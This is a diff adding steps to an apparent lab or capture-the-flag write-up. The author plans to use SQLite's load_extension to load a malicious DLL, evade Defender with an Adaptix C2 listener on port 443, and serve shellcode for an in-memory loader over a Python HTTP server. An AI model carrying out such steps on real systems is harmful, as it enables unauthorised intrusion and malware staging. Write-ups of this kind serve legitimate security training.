@@ -255,5 +255,17 @@ So i coerced auth to my machine and it shows the app is running as `web` but thi
 
 But this also tells me that `load_extension` is allowed here, i can use this and pull from a malicious DLL
 
-So im going to assumde defender is on, so i cannot just throw a msfvenom DLL at it, becuase of this ill spin up my adaptix ser
+So im going to assumde defender is on, so i cannot just throw a msfvenom DLL at it, becuase of this ill spin up my adaptix server
+
+![](Pasted%20image%2020261230185908.png)
+
+Ill first start a listener on port 443
+
+From this ill generate `http.x64.bin` which is shellcode which ill load into memory using a shellcode loader
+
+```python
+python3 -m http.server 80
+```
+
+Ill host the shellcode on my server
 
